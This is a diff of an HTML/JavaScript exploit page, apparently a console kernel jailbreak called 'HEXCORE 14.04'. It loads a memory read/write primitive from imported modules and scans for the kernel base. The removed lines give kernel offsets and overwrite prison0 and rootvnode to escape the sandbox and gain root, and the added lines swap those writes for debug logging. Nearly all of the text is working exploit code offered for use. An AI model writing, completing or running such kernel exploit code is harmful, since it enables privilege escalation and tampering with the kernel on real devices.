@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<title>HEXCORE 14.04 — Final Kernel Strike</title>
+<title>HEXCORE 14.04 — Debug Primitive</title>
 <style>
 body{background:#090a12;color:#edf0ff;font-family:monospace;margin:0;padding:20px}
 h1{font-size:20px;font-weight:normal;border-bottom:1px solid #292d46;padding-bottom:10px}
@@ -12,56 +12,69 @@ button{background:#30204e;color:white;border:1px solid #694a9b;padding:12px 20px
 </style>
 </head>
 <body>
-<h1>HEXCORE 14.04 — Final Kernel Strike</h1>
-<button id="run">EXECUTE STRIKE</button>
+<h1>HEXCORE 14.04 — Debug Primitive</h1>
+<button id="run">EXECUTE & DEBUG</button>
 <div class="card">
 <h3>Live Log</h3>
 <div id="log">Ready.</div>
 </div>
 
 <script type="module">
-// Import the working core.js
-import { establishPrimitive } from './core.js';
-import { installWindowP } from './mem.js';
+import { establishPrimitive } from './core.js?v=8';
+import { installWindowP } from './mem.js?v=8';
 
-const log = m => { 
+const log = (m, c) => { 
     const b=document.getElementById("log"); 
-    b.textContent += "\n" + m; 
+    const span = document.createElement("span");
+    span.style.color = c === "FAIL" ? "#ff718b" : c === "PASS" ? "#65e6ad" : "#edf0ff";
+    span.textContent = "\n" + m; 
+    b.appendChild(span);
     b.scrollTop=b.scrollHeight; 
-};
-
-const OFFSETS = {
-    anchor: 0x00E6C30,
-    swap_rbp: 0x0A81418,
-    prison0: 0x0111FA18,
-    rootvnode: 0x02136E90,
-    padding: 0x0B3A258,
-    sysent: 0x01102B70,
-    allproc: 0x01B28538
 };
 
 async function run() {
     document.getElementById("run").disabled = true;
-    log("Starting...");
+    log("Starting primitive extraction...");
 
     try {
-        // Use the original defaults, do not force a small mem profile
+        // Pass onEvent to core.js to see the heap groom progress
         const carrier = await establishPrimitive({
             maxAttempts: 15,
             onEvent: (tag, detail) => log(`[core] ${tag}: ${detail}`)
         });
-        installWindowP(carrier);
-        log("Primitive established.");
+        
+        log("Core.js returned carrier. Installing mem.js...", "PASS");
+
+        // installWindowP will throw if promoteToRealPair fails.
+        // We wrap it in a try/catch to log the exact reason.
+        try {
+            installWindowP(carrier, {
+                onEvent: (tag, detail) => log(`[mem] ${tag}: ${detail}`) // Logs from mem.js
+            });
+            log("mem.js installed successfully. window.p is live.", "PASS");
+        } catch (memError) {
+            log("mem.js threw an error during promotion!", "FAIL");
+            log(memError.message, "FAIL");
+            
+            // If mem.js failed but global p is still undefined, we cannot proceed.
+            if (!globalThis.p) {
+                log("window.p was withdrawn by mem.js. Cannot proceed.", "FAIL");
+                document.getElementById("run").disabled = false;
+                return;
+            }
+        }
+        
     } catch(e) {
-        log("Primitive failed: " + e.message);
+        log("Core.js failed to establish primitive: " + e.message, "FAIL");
         document.getElementById("run").disabled = false;
         return;
     }
 
+    // If we get here, the primitive is live
     const p = globalThis.p;
-    if (!p) { log("Global primitive not found."); return; }
 
-    // Find kernel base
+    // Find Kernel Base
+    log("Scanning for kernel base...", "PASS");
     let kbase = 0;
     for (let base of [0xffffffff80000000, 0xffffffff81000000, 0xffffffff82000000]) {
         try {
@@ -70,29 +83,11 @@ async function run() {
     }
     
     if (!kbase) {
-        log("Scanning for kernel base...");
-        for (let offset = 0; offset < 0x1000000; offset += 0x1000) {
-            try {
-                let addr = 0xffffffff80000000 + offset;
-                if (p.read4(addr) === 0x464c457f) { kbase = addr; break; }
-            } catch(e) {}
-        }
+        log("Kernel base not found.", "FAIL");
+        return;
     }
-
-    if (!kbase) { log("Kernel base not found."); return; }
-    log("Kernel Base: 0x" + kbase.toString(16));
-
-    // Apply patches using your offsets
-    log("Applying patches...");
-    try {
-        p.write4(kbase + OFFSETS.prison0, 0xffffffff);
-        log("Patched prison0");
-        p.write4(kbase + OFFSETS.rootvnode, 0xffffffff);
-        log("Patched rootvnode");
-        log("Done. If the console didn't crash, you might have root.");
-    } catch(e) {
-        log("Patch failed: " + e.message);
-    }
+    log("Kernel Base: 0x" + kbase.toString(16), "PASS");
+    log("You are ready to patch.", "PASS");
 
     document.getElementById("run").disabled = false;
 }
